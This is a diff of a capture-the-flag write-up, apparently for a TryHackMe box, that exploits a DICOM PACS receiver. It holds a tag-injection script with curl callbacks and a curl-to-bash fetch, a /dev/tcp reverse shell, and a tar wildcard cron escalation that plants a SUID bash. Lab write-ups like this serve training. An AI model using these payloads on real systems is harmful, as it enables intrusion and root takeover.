@@ -200,43 +200,60 @@ There is no query path to abuse. The only verb that matters is *push* —
 which means the attack surface is whatever the receiver does with a study
 once it lands.
 
-## 6. User flag — command injection through a DICOM tag
+## 6. User flag — RCE via DICOM metadata injection
 
-Storage receivers are commonly wired to run a command for each received
-file — `storescp --exec-on-reception` — to sort, convert or notify. If
-that command is built by dropping DICOM metadata into a shell string, then
-whoever can send a study can run commands. We can send studies.
+The PACS server (or an associated report-processing job) passes the DICOM
+`InstitutionName` tag — (0008,0080), VR `LO`, 64-character limit — into a
+shell command unsanitised. Shell metacharacters in that field achieve
+command injection on C-STORE.
 
-Finding the unsafe field is methodical rather than clever. Build minimal
-Secondary Capture objects with `pydicom`, put a callback payload in one
-tag at a time, send each with `storescu`, and watch a listener to see
-which tag phones home:
+Confirmation was out-of-band. Build a test object with `pydicom`, put a
+callback in the tag, and watch a listener:
 
 ```python
-# one probe per candidate tag; separators tested in a shell context
-payload = 'x;curl -s http://<attacker>:8000/HIT_InstitutionName;'
-ds.InstitutionName = payload          # tag (0008,0080)
+import pydicom
+from pydicom.data import get_testdata_file
+from pydicom.uid import generate_uid
+
+ATTACKER_IP = "<attacker>"
+
+ds = pydicom.dcmread(get_testdata_file('CT_small.dcm'))
+ds.file_meta.MediaStorageSOPInstanceUID = generate_uid()
+ds.SOPInstanceUID = ds.file_meta.MediaStorageSOPInstanceUID
+ds.StudyInstanceUID = generate_uid()
+ds.SeriesInstanceUID = generate_uid()
+
+ds.InstitutionName = f"x;curl -s http://{ATTACKER_IP}:8000/HIT_InstitutionName;"
+ds.save_as("inj.dcm", write_like_original=False)
 ```
 
 ```bash
-storescu -aec <called-ae> -aet <calling-ae> <target> 11112 probe.dcm
+python3 -m http.server 8000        # listener
+storescu -aec <called-ae> -aet <calling-ae> <target> 11112 inj.dcm
 ```
 
-The callbacks come back for **InstitutionName**. That field is being
-interpolated into a shell command without quoting, so a semicolon in the
-tag value is a command separator on the server. From a callback to a
-shell is one step — fetch a small script and pipe it to bash:
+The listener received the callback hit — unsanitised shell execution of the
+field value, confirmed.
+
+> **Note:** each push needs fresh `SOPInstanceUID` / `StudyInstanceUID` /
+> `SeriesInstanceUID` values (`generate_uid()`), or the PACS silently
+> rejects or ignores the duplicate.
+
+Exploitation is the same field with the payload swapped, still well under
+the 64-character VR limit:
 
 ```python
-ds.InstitutionName = 'x;curl -s http://<attacker>:8000/c|bash;'
+ds.InstitutionName = f"x;bash -c 'bash -i >& /dev/tcp/{ATTACKER_IP}/4444 0>&1';"
 ```
 
-```text
-uid=116(orthanc) gid=123(orthanc) groups=123(orthanc)
+```bash
+nc -lvnp 4444
+storescu -aec <called-ae> -aet <calling-ae> <target> 11112 inj2.dcm
 ```
 
-Code execution lands as `orthanc`, the service account running the
-receiver, and the user flag is readable from that context:
+The shell landed on the `nc` listener as `orthanc`, the service account
+running the receiver — initial foothold obtained, and the user flag is
+readable from that context:
 
 ```text
 THM{████████████████████████}
@@ -250,43 +267,43 @@ is the same one that has lived in upload handlers for thirty years.
 ## 7. Root — the backup script trusts filenames
 
 Enumeration as `orthanc` turns up the clinic's housekeeping: a root-owned
-backup script, run by cron every five minutes, archiving the study store.
+cron job archiving a world-writable directory.
 
 ```bash
-# /etc/cron.d/orthanc-backup
-*/5 * * * * root /opt/cypher-imaging/bin/backup-archive.sh >/dev/null 2>&1
+cat /etc/cron.d/orthanc-backup
+# */5 * * * * root /opt/cypher-imaging/bin/backup-archive.sh >/dev/null 2>&1
 
-# backup-archive.sh (the interesting line)
-cd /var/lib/orthanc/archive && tar czf /var/backups/orthanc-archive.tgz *
+cat /opt/cypher-imaging/bin/backup-archive.sh
+# cd /var/lib/orthanc/archive && tar czf /var/backups/orthanc-archive.tgz *
 ```
 
-Two facts combine badly:
-
-1. The archive directory is **writable by `orthanc`** — the account we
-   already control.
-2. The script archives with a bare `*`, so the shell expands every
-   filename in that directory straight into tar's argument list.
-
-Filenames are therefore options. The classic tar trick applies: create
-files whose names tar parses as `--checkpoint` and
-`--checkpoint-action=exec=...`, plus the script those options should run.
-On the next cron tick, tar — running as root — honours them.
+`tar` is invoked with an unglobbed `*` over a directory the `orthanc` user
+can write to — classic GTFOBins wildcard/checkpoint injection, running as
+root every five minutes. Filenames are therefore options:
 
 ```bash
 cd /var/lib/orthanc/archive
 
-cat > exploit.sh <<'EOF'
-cp /root/root.txt /var/lib/orthanc/archive/root_flag.txt
-chmod 644 /var/lib/orthanc/archive/root_flag.txt
-EOF
-chmod +x exploit.sh
+cat > shell.sh <<'SH'
+#!/bin/bash
+cp /bin/bash /tmp/rootbash
+chmod +s /tmp/rootbash
+SH
+chmod +x shell.sh
 
-touch -- '--checkpoint=1'
-touch -- '--checkpoint-action=exec=sh exploit.sh'
+touch -- "--checkpoint=1"
+touch -- "--checkpoint-action=exec=sh shell.sh"
 ```
 
-Within five minutes the backup runs, the checkpoint action fires as root,
-and the root flag is copied somewhere `orthanc` can read it:
+Wait for the cron job to fire (up to five minutes). Tar's glob expansion
+picks up the two dash-prefixed filenames as flags, runs `shell.sh` as root,
+and drops a SUID copy of bash:
+
+```bash
+/tmp/rootbash -p
+```
+
+Root shell obtained, and with it the root flag:
 
 ```text
 THM{████████████████████████}
@@ -357,6 +374,12 @@ the people already had.
 | # | Where | Flag |
 |---:|---|---|
 | 1 | User flag, readable as `orthanc` | `THM{████████████████████████}` |
-| 2 | Root flag, copied out by the backup cron | `THM{████████████████████████}` |
+| 2 | Root flag, via SUID bash from the backup cron | `THM{████████████████████████}` |
 
 Flag values omitted to keep this write-up spoiler-light.
+
+---
+
+## Series navigation
+
+[← SQ2](https://github.com/its-sparky/SQ2-AoC-2026-Box-Office_writeup) · [SQ4 →](https://github.com/its-sparky/SQ4-AoC-2026-Hand-Me-Down_writeup)
